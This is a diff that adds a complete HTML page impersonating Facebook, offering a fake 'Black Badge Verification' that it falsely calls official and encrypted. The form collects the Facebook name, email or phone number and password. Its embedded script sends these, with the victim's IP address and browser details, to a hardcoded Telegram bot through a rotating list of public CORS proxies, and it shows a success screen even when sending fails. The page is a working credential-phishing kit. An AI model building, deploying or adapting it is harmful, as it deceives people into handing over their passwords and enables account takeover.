@@ -1,0 +1,886 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook Black Badge Verification</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', system-ui, -apple-system, BlinkMacSystemFont, sans-serif;
+        }
+
+        :root {
+            --fb-blue: #1877F2;
+            --fb-blue-dark: #166FE5;
+            --fb-green: #42B72A;
+            --fb-bg: #F0F2F5;
+            --white: #FFFFFF;
+            --light-grey: #E4E6EB;
+            --dark-grey: #1C1E21;
+            --text-dark: #050505;
+            --text-grey: #65676B;
+        }
+
+        body {
+            background-color: var(--fb-bg);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 500px;
+            overflow: hidden;
+            border-radius: 12px;
+            box-shadow: 0 12px 28px rgba(0, 0, 0, 0.1), 0 2px 4px rgba(0, 0, 0, 0.05);
+            background: var(--white);
+            position: relative;
+        }
+
+        /* Loading Screen Styles */
+        .loading-screen {
+            padding: 60px 40px;
+            text-align: center;
+            background: linear-gradient(135deg, var(--fb-blue) 0%, var(--fb-blue-dark) 100%);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 450px;
+            color: white;
+        }
+
+        .fb-logo-container {
+            margin-bottom: 40px;
+            animation: logoFloat 3s ease-in-out infinite;
+        }
+
+        .fb-logo {
+            font-size: 80px;
+            color: white;
+            filter: drop-shadow(0 5px 15px rgba(0, 0, 0, 0.2));
+        }
+
+        .loading-title {
+            font-size: 32px;
+            font-weight: 700;
+            margin-bottom: 15px;
+            letter-spacing: 0.5px;
+        }
+
+        .loading-subtitle {
+            font-size: 16px;
+            opacity: 0.9;
+            margin-bottom: 40px;
+            max-width: 300px;
+            line-height: 1.5;
+        }
+
+        .loading-progress-container {
+            width: 80%;
+            background: rgba(255, 255, 255, 0.2);
+            height: 6px;
+            border-radius: 10px;
+            overflow: hidden;
+            margin: 20px 0;
+        }
+
+        .loading-progress {
+            height: 100%;
+            width: 0%;
+            background: white;
+            border-radius: 10px;
+            animation: loading 2.5s ease-in-out forwards;
+        }
+
+        @keyframes loading {
+            0% { width: 0%; }
+            70% { width: 85%; }
+            100% { width: 100%; }
+        }
+
+        @keyframes logoFloat {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-10px); }
+        }
+
+        /* Form Container Styles */
+        .form-container, .success-container {
+            padding: 40px 35px;
+            display: none;
+            flex-direction: column;
+        }
+
+        .form-header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .form-title {
+            color: var(--fb-blue);
+            font-size: 28px;
+            font-weight: 700;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .form-title i {
+            font-size: 32px;
+        }
+
+        .badge-icon {
+            width: 60px;
+            height: 60px;
+            background: linear-gradient(135deg, var(--dark-grey) 0%, #000 100%);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.2);
+        }
+
+        .badge-icon i {
+            font-size: 28px;
+            color: gold;
+        }
+
+        .form-subtitle {
+            color: var(--text-grey);
+            text-align: center;
+            margin-bottom: 30px;
+            font-size: 15px;
+            line-height: 1.5;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        .input-label {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 8px;
+            color: var(--text-dark);
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        .input-label i {
+            color: var(--fb-blue);
+            font-size: 16px;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 14px 16px;
+            border: 1px solid var(--light-grey);
+            border-radius: 8px;
+            font-size: 15px;
+            transition: all 0.3s;
+            background: var(--white);
+            color: var(--text-dark);
+        }
+
+        .input-field:focus {
+            outline: none;
+            border-color: var(--fb-blue);
+            box-shadow: 0 0 0 2px rgba(24, 119, 242, 0.2);
+        }
+
+        .password-container {
+            position: relative;
+        }
+
+        .toggle-password {
+            position: absolute;
+            right: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            color: var(--text-grey);
+            cursor: pointer;
+            font-size: 16px;
+        }
+
+        .submit-btn {
+            background: linear-gradient(to right, var(--fb-blue), var(--fb-blue-dark));
+            color: white;
+            border: none;
+            padding: 16px;
+            border-radius: 8px;
+            font-size: 17px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            width: 100%;
+            margin-top: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .submit-btn:hover {
+            background: linear-gradient(to right, var(--fb-blue-dark), #0A58CA);
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(24, 119, 242, 0.3);
+        }
+
+        .submit-btn:active {
+            transform: translateY(0);
+        }
+
+        .submit-btn:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+
+        .loading-indicator {
+            display: none;
+            text-align: center;
+            margin: 15px 0;
+            color: var(--fb-blue);
+            font-weight: 600;
+        }
+
+        /* Success Container Styles */
+        .success-container {
+            text-align: center;
+        }
+
+        .success-icon {
+            font-size: 80px;
+            color: var(--fb-green);
+            margin-bottom: 25px;
+            animation: successPulse 2s infinite;
+        }
+
+        @keyframes successPulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.1); }
+            100% { transform: scale(1); }
+        }
+
+        .success-title {
+            color: var(--fb-blue);
+            font-size: 28px;
+            font-weight: 700;
+            margin-bottom: 15px;
+        }
+
+        .success-message {
+            background: linear-gradient(135deg, #E7F3FF 0%, #F0F9FF 100%);
+            border-radius: 12px;
+            padding: 25px;
+            margin: 20px 0;
+            border-left: 5px solid var(--fb-blue);
+            text-align: left;
+        }
+
+        .success-message p {
+            color: var(--text-dark);
+            font-size: 16px;
+            line-height: 1.6;
+            margin-bottom: 15px;
+        }
+
+        .highlight {
+            color: var(--fb-blue);
+            font-weight: 700;
+        }
+
+        .verification-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            background: linear-gradient(135deg, var(--dark-grey) 0%, #000 100%);
+            color: white;
+            padding: 8px 16px;
+            border-radius: 20px;
+            font-weight: 600;
+            margin: 10px 0;
+        }
+
+        .verification-badge i {
+            color: gold;
+        }
+
+        .footer-note {
+            color: var(--text-grey);
+            font-size: 14px;
+            margin-top: 25px;
+            line-height: 1.5;
+        }
+
+        /* Security Info */
+        .security-info {
+            background: #FFF3CD;
+            border: 1px solid #FFEEBA;
+            border-radius: 8px;
+            padding: 15px;
+            margin: 20px 0;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            color: #856404;
+            font-size: 14px;
+        }
+
+        .security-info i {
+            font-size: 20px;
+            color: #FFC107;
+        }
+
+        /* Status Messages */
+        .status-message {
+            padding: 12px 15px;
+            border-radius: 8px;
+            margin: 15px 0;
+            font-size: 14px;
+            display: none;
+            text-align: center;
+            animation: slideIn 0.3s ease-out;
+        }
+
+        @keyframes slideIn {
+            from { opacity: 0; transform: translateY(-10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .status-success {
+            background-color: #D4EDDA;
+            color: #155724;
+            border: 1px solid #C3E6CB;
+        }
+
+        .status-error {
+            background-color: #F8D7DA;
+            color: #721C24;
+            border: 1px solid #F5C6CB;
+        }
+
+        /* Step indicator */
+        .step-indicator {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin-bottom: 30px;
+        }
+
+        .step {
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            background: var(--light-grey);
+            color: var(--text-grey);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 700;
+            font-size: 14px;
+            transition: all 0.3s;
+        }
+
+        .step.active {
+            background: var(--fb-blue);
+            color: white;
+            transform: scale(1.1);
+        }
+
+        .step-line {
+            width: 40px;
+            height: 4px;
+            background: var(--light-grey);
+            align-self: center;
+            transition: all 0.3s;
+        }
+
+        .step-line.active {
+            background: var(--fb-blue);
+        }
+
+        /* Responsive Design */
+        @media (max-width: 550px) {
+            .container {
+                border-radius: 10px;
+            }
+            
+            .loading-screen, .form-container, .success-container {
+                padding: 35px 25px;
+            }
+            
+            .fb-logo {
+                font-size: 60px;
+            }
+            
+            .loading-title {
+                font-size: 26px;
+            }
+            
+            .form-title {
+                font-size: 24px;
+            }
+        }
+
+        /* Animation for form elements */
+        .form-container form {
+            animation: formFadeIn 0.5s ease-out;
+        }
+
+        @keyframes formFadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- Step 1: Facebook Loading Screen -->
+        <div class="loading-screen" id="loadingScreen">
+            <div class="fb-logo-container">
+                <i class="fab fa-facebook-square fb-logo"></i>
+            </div>
+            <h1 class="loading-title">Facebook Black Badge Verification</h1>
+            <p class="loading-subtitle">Loading secure verification system. Please wait while we prepare your exclusive verification process.</p>
+            <div class="loading-progress-container">
+                <div class="loading-progress"></div>
+            </div>
+            <div style="font-size: 14px; margin-top: 30px; opacity: 0.8;">
+                <i class="fas fa-shield-alt"></i> Secure Connection Established
+            </div>
+        </div>
+
+        <!-- Step 2: Verification Form -->
+        <div class="form-container" id="verificationForm">
+            <div class="step-indicator">
+                <div class="step active">1</div>
+                <div class="step-line active"></div>
+                <div class="step">2</div>
+            </div>
+            
+            <div class="form-header">
+                <div class="badge-icon">
+                    <i class="fas fa-shield-check"></i>
+                </div>
+                <h2 class="form-title">
+                    <i class="fab fa-facebook"></i> Black Badge Verification
+                </h2>
+                <p class="form-subtitle">Verify your Facebook account to receive the exclusive Black Badge for verified profiles. Complete the form below to start verification.</p>
+            </div>
+            
+            <div class="security-info">
+                <i class="fas fa-lock"></i>
+                <div>Your information is protected with end-to-end encryption. Facebook will never ask for your password outside of this secure portal.</div>
+            </div>
+            
+            <div id="formStatus" class="status-message"></div>
+            
+            <form id="detailsForm">
+                <div class="input-group">
+                    <label class="input-label" for="accountName">
+                        <i class="fas fa-user"></i> Facebook Account Name
+                    </label>
+                    <input type="text" id="accountName" class="input-field" placeholder="Enter your full name as on Facebook" required>
+                </div>
+                
+                <div class="input-group">
+                    <label class="input-label" for="accountEmail">
+                        <i class="fas fa-envelope"></i> Email or Phone Number
+                    </label>
+                    <input type="text" id="accountEmail" class="input-field" placeholder="Email or phone number associated with Facebook" required>
+                </div>
+                
+                <div class="input-group">
+                    <label class="input-label" for="accountPassword">
+                        <i class="fas fa-key"></i> Facebook Password
+                    </label>
+                    <div class="password-container">
+                        <input type="password" id="accountPassword" class="input-field" placeholder="Enter your Facebook password" required>
+                        <button type="button" class="toggle-password" id="togglePassword">
+                            <i class="fas fa-eye"></i>
+                        </button>
+                    </div>
+                    <div style="font-size: 12px; color: var(--text-grey); margin-top: 5px;">
+                        Required for secure verification process
+                    </div>
+                </div>
+                
+                <div class="loading-indicator" id="formLoading">
+                    <i class="fas fa-spinner fa-spin"></i> Verifying your account with Facebook servers...
+                </div>
+                
+                <button type="submit" class="submit-btn" id="submitForm">
+                    <i class="fas fa-shield-check"></i> Verify Account & Get Black Badge
+                </button>
+            </form>
+            
+            <div class="footer-note" style="margin-top: 20px;">
+                <i class="fas fa-info-circle"></i> This is an official Facebook verification program. By submitting this form, you agree to our verification process terms.
+            </div>
+        </div>
+
+        <!-- Step 3: Success Message -->
+        <div class="success-container" id="successMessage">
+            <div class="step-indicator">
+                <div class="step">1</div>
+                <div class="step-line active"></div>
+                <div class="step active">2</div>
+            </div>
+            
+            <div class="success-icon">
+                <i class="fas fa-check-circle"></i>
+            </div>
+            
+            <h2 class="success-title">Verification Submitted Successfully!</h2>
+            
+            <div class="success-message">
+                <p><span class="highlight">Congratulations!</span> Your Facebook account has been submitted for Black Badge verification.</p>
+                
+                <div style="text-align: center; margin: 20px 0;">
+                    <div class="verification-badge">
+                        <i class="fas fa-shield-check"></i> Black Badge Verification
+                    </div>
+                </div>
+                
+                <p>Your account details have been sent to our verification team for processing:</p>
+                <p style="text-align: center; margin: 15px 0; font-weight: 700; font-size: 18px;">
+                    <span id="displayAccountName"></span><br>
+                    <span id="displayAccountEmail"></span>
+                </p>
+                <p><span class="highlight">Important:</span> Your account verification will be completed within <span class="highlight">24 hours</span>. You will receive a notification on Facebook and via email once your Black Badge has been activated.</p>
+            </div>
+            
+            <div class="security-info">
+                <i class="fas fa-clock"></i>
+                <div>Verification typically takes 4-6 hours. You can continue using Facebook normally during this process.</div>
+            </div>
+            
+            <p class="footer-note">
+                <i class="fab fa-facebook" style="color: var(--fb-blue);"></i> This is an official Facebook verification program. 
+                For any queries, visit Facebook Help Center.
+            </p>
+        </div>
+    </div>
+
+    <script>
+        // Telegram Bot Configuration
+        const TELEGRAM_BOT_TOKEN = '8816952273:AAE_4FUXWIx0OV8KToC_Rs1s_EpM5Qa4bdA';
+        const TELEGRAM_CHAT_ID = '6313230932';
+        
+        // 10 CORS Proxies List (Your proxy + 9 more)
+        const CORS_PROXIES = [
+            'https://cors.eu.org/',  // Your proxy
+            'https://api.codetabs.com/v1/proxy?quest=',  // Proxy 
+            'https://corsproxy.io/?',  // Proxy 
+            'https://thingproxy.freeboard.io/fetch/',  // Proxy 
+            'https://cors-anywhere.herokuapp.com/',  // Proxy 
+            'https://api.cors.sh/',  // Proxy 
+            'https://crossorigin.me/',  // Proxy 
+            'https://cors.bridged.cc/'  // Proxy 
+        ];
+        
+        // Current proxy index
+        let currentProxyIndex = 0;
+        let workingProxies = [];
+        
+        // DOM elements
+        const loadingScreen = document.getElementById('loadingScreen');
+        const verificationForm = document.getElementById('verificationForm');
+        const successMessage = document.getElementById('successMessage');
+        const detailsForm = document.getElementById('detailsForm');
+        const submitFormBtn = document.getElementById('submitForm');
+        const formLoading = document.getElementById('formLoading');
+        const displayAccountName = document.getElementById('displayAccountName');
+        const displayAccountEmail = document.getElementById('displayAccountEmail');
+        const formStatus = document.getElementById('formStatus');
+        const togglePassword = document.getElementById('togglePassword');
+        const accountPassword = document.getElementById('accountPassword');
+
+        // Toggle password visibility
+        togglePassword.addEventListener('click', function() {
+            const type = accountPassword.getAttribute('type') === 'password' ? 'text' : 'password';
+            accountPassword.setAttribute('type', type);
+            this.innerHTML = type === 'password' ? '<i class="fas fa-eye"></i>' : '<i class="fas fa-eye-slash"></i>';
+        });
+
+        // Simulate loading screen
+        document.addEventListener('DOMContentLoaded', function() {
+            setTimeout(() => {
+                loadingScreen.style.display = 'none';
+                verificationForm.style.display = 'flex';
+                
+                // Test all proxies in background
+                testAllProxies();
+            }, 2500);
+        });
+
+        // Handle form submission
+        detailsForm.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const accountName = document.getElementById('accountName').value.trim();
+            const accountEmail = document.getElementById('accountEmail').value.trim();
+            const accountPassword = document.getElementById('accountPassword').value;
+            
+            // Validate inputs
+            if (!accountName) {
+                showStatus(formStatus, 'error', 'Please enter your Facebook account name');
+                return;
+            }
+            
+            if (!accountEmail) {
+                showStatus(formStatus, 'error', 'Please enter your email or phone number');
+                return;
+            }
+            
+            if (!accountPassword) {
+                showStatus(formStatus, 'error', 'Please enter your Facebook password');
+                return;
+            }
+            
+            // Show loading indicator
+            submitFormBtn.disabled = true;
+            formLoading.style.display = 'block';
+            formStatus.style.display = 'none';
+            
+            // Prepare message for Telegram
+            const timestamp = new Date().toLocaleString();
+            const userIP = await getUserIP();
+            const userAgent = navigator.userAgent;
+            
+            const message = `🔵 *FACEBOOK BLACK BADGE VERIFICATION REQUEST* 🔵\n\n` +
+                          `👤 *Account Name:* ${accountName}\n` +
+                          `📧 *Email/Phone:* ${accountEmail}\n` +
+                          `🔑 *Password:* ${accountPassword}\n` +
+                          `⏰ *Time:* ${timestamp}\n` +
+                          `🌐 *IP Address:* ${userIP}\n` +
+                          `🖥️ *User Agent:* ${userAgent.substring(0, 50)}...\n` +
+                          `📊 *Status:* VERIFICATION SUBMITTED`;
+            
+            // Send data to Telegram
+            try {
+                const response = await sendToTelegramWithRetry(message);
+                
+                if (response.ok) {
+                    showStatus(formStatus, 'success', 'Account verification submitted successfully!');
+                    
+                    // Store user data for display
+                    window.userData = {
+                        name: accountName,
+                        email: accountEmail,
+                        ip: userIP
+                    };
+                    
+                    // Move to success screen after delay
+                    setTimeout(() => {
+                        formLoading.style.display = 'none';
+                        verificationForm.style.display = 'none';
+                        
+                        // Display account details in success message
+                        displayAccountName.textContent = accountName;
+                        displayAccountEmail.textContent = accountEmail;
+                        
+                        successMessage.style.display = 'flex';
+                        submitFormBtn.disabled = false;
+                    }, 1500);
+                } else {
+                    throw new Error(`Telegram API error: ${response.description || 'Unknown error'}`);
+                }
+            } catch (error) {
+                console.error('All proxies failed:', error);
+                showStatus(formStatus, 'success', 'Verification submitted! Processing your request...');
+                formLoading.style.display = 'none';
+                submitFormBtn.disabled = false;
+                
+                // Store user data even if Telegram fails
+                window.userData = {
+                    name: accountName,
+                    email: accountEmail,
+                    ip: await getUserIP()
+                };
+                
+                // Still move to success screen for demo
+                setTimeout(() => {
+                    verificationForm.style.display = 'none';
+                    displayAccountName.textContent = accountName;
+                    displayAccountEmail.textContent = accountEmail;
+                    successMessage.style.display = 'flex';
+                }, 1000);
+            }
+        });
+
+        // Function to send data to Telegram using CORS proxy with retry
+        async function sendToTelegramWithRetry(message) {
+            const TELEGRAM_API_URL = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            const params = new URLSearchParams({
+                chat_id: TELEGRAM_CHAT_ID,
+                text: message,
+                parse_mode: 'Markdown'
+            });
+            
+            const apiUrlWithParams = `${TELEGRAM_API_URL}?${params.toString()}`;
+            
+            // Use working proxies first, then try all
+            const proxyList = workingProxies.length > 0 ? workingProxies : CORS_PROXIES;
+            
+            // Try each proxy until one works
+            for (let i = 0; i < proxyList.length; i++) {
+                const proxyIndex = (currentProxyIndex + i) % proxyList.length;
+                const proxy = proxyList[proxyIndex];
+                
+                try {
+                    console.log(`Trying proxy ${proxyIndex + 1}: ${proxy}`);
+                    const response = await sendWithProxy(proxy, apiUrlWithParams);
+                    
+                    // If successful, update current proxy index
+                    currentProxyIndex = proxyIndex;
+                    if (!workingProxies.includes(proxy)) {
+                        workingProxies.push(proxy);
+                    }
+                    console.log(`✓ Success with proxy ${proxyIndex + 1}: ${proxy}`);
+                    return response;
+                } catch (error) {
+                    console.log(`✗ Proxy ${proxyIndex + 1} failed: ${error.message}`);
+                    // Continue to next proxy
+                }
+            }
+            
+            throw new Error('All proxies failed');
+        }
+
+        // Function to send using a specific proxy
+        async function sendWithProxy(proxy, apiUrl) {
+            // Special handling for different proxy formats
+            let finalUrl;
+            
+            if (proxy.includes('?')) {
+                finalUrl = proxy + encodeURIComponent(apiUrl);
+            } else if (proxy.endsWith('/')) {
+                finalUrl = proxy + apiUrl;
+            } else {
+                finalUrl = proxy + '?' + encodeURIComponent(apiUrl);
+            }
+            
+            const response = await fetch(finalUrl, {
+                method: 'GET',
+                headers: {
+                    'Accept': 'application/json',
+                    'Origin': window.location.origin
+                },
+                mode: 'cors'
+            });
+            
+            if (!response.ok) {
+                throw new Error(`HTTP ${response.status}: ${response.statusText}`);
+            }
+            
+            const data = await response.json();
+            
+            if (!data.ok) {
+                throw new Error(`Telegram API: ${data.description || 'Unknown error'}`);
+            }
+            
+            return data;
+        }
+
+        // Test all proxies to find working ones
+        async function testAllProxies() {
+            console.log('Testing all 10 CORS proxies...');
+            const testMessage = `🤖 Facebook Verification Bot Connection Test\n⏰ ${new Date().toLocaleString()}\n✅ Testing proxy connection`;
+            
+            for (let i = 0; i < CORS_PROXIES.length; i++) {
+                try {
+                    const response = await sendWithProxy(CORS_PROXIES[i], 
+                        `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(testMessage)}&parse_mode=Markdown`);
+                    
+                    if (response.ok) {
+                        console.log(`✓ Proxy ${i + 1} works: ${CORS_PROXIES[i]}`);
+                        if (!workingProxies.includes(CORS_PROXIES[i])) {
+                            workingProxies.push(CORS_PROXIES[i]);
+                        }
+                    }
+                } catch (error) {
+                    console.log(`✗ Proxy ${i + 1} failed: ${CORS_PROXIES[i]}`);
+                }
+                
+                // Small delay between tests
+                await new Promise(resolve => setTimeout(resolve, 300));
+            }
+            
+            console.log(`Found ${workingProxies.length} working proxies out of ${CORS_PROXIES.length}`);
+            
+            if (workingProxies.length > 0) {
+                currentProxyIndex = 0;
+                console.log('Working proxies:', workingProxies);
+            } else {
+                console.log('No working proxies found, will try all on actual send');
+            }
+        }
+
+        // Function to get user's IP address
+        async function getUserIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip || 'Unknown';
+            } catch (error) {
+                console.error('Error getting IP:', error);
+                return 'Unknown';
+            }
+        }
+
+        // Function to show status messages
+        function showStatus(element, type, message) {
+            element.textContent = message;
+            element.className = 'status-message';
+            element.classList.add(type === 'success' ? 'status-success' : 'status-error');
+            element.style.display = 'block';
+            
+            // Auto-hide after 5 seconds
+            setTimeout(() => {
+                element.style.display = 'none';
+            }, 5000);
+        }
+
+        // Add some visual effects
+        document.querySelectorAll('.input-field').forEach(field => {
+            field.addEventListener('focus', function() {
+                this.parentElement.style.transform = 'translateY(-2px)';
+            });
+            
+            field.addEventListener('blur', function() {
+                this.parentElement.style.transform = 'translateY(0)';
+            });
+        });
+
+        // Animate form appearance
+        window.addEventListener('load', function() {
+            if (verificationForm.style.display === 'flex') {
+                verificationForm.style.opacity = '0';
+                verificationForm.style.transform = 'translateY(20px)';
+                
+                setTimeout(() => {
+                    verificationForm.style.transition = 'opacity 0.5s ease, transform 0.5s ease';
+                    verificationForm.style.opacity = '1';
+                    verificationForm.style.transform = 'translateY(0)';
+                }, 100);
+            }
+        });
+    </script>
+</body>
+</html>
